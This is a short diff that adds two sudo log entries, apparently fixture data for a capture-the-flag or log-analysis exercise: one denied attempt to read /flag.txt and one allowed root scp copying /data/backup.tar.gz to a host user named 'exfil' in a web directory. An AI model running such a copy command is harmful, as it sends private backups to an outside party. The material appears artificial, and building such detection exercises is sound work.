@@ -1,0 +1,2 @@
+Apr 9 23:46:30 : administrator : user NOT in sudoers ; TTY=pts/2 ; PWD=/home/administrator ; USER=root ; COMMAND=/bin/cat /flag.txt
+Apr 9 23:55:22 : svc_deploy : command allowed ; TTY=pts/3 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/scp /data/backup.tar.gz exfil@192.168.1.100:/var/www/html/
